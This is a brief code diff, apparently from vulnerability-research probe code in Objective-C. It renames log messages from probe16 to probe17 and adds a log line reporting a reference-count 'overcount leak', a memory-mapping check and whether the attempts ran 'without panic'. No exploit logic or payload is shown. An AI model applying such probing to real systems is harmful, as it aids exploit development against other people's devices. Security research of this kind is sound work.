+        [[ProbeLog shared] log:@"probe17: B closed cleanly post_vec=%d mapped=%d (bit0=1 => overcount leak D<0; bit0=0 => D=0)",
+            postvec, p17_mapping_present(probe_uaddr)];
     }
 
-    [[ProbeLog shared] log:@"probe16: all attempts completed without panic"];
+    [[ProbeLog shared] log:@"probe17: all attempts completed without panic"];
 }
